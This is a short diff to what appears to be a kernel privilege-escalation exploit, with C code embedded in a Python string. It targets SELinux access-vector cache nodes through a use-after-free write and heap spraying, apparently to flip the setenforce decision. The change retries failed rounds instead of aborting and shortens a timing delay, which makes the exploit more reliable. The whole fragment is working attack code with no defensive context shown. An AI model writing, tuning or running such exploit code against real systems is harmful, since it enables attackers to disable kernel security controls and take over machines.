@@ -741,8 +741,9 @@ AVC_PARENT = r'''    int avc_ok = 0;
             break;
         }
         if (!rb.ncand || !rb.cand[0]) {
-            printf("[-] avc: no candidate node\n");
-            break;
+            printf("[-] avc: round %d no candidate node; retry\n",
+                   round + 1);
+            continue;
         }
         /* Pick the newest candidate (last allocated): security:setenforce
          * is checked after the file:write open/permission decisions, so
@@ -755,7 +756,7 @@ AVC_PARENT = r'''    int avc_ok = 0;
 
             (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);
             spray_drain();
-            usleep(50000);
+            usleep(30000);
             if (write(go, "R", 1) != 1)
                 break;
             if (read_full(st, &enf, sizeof(enf)) != 0)
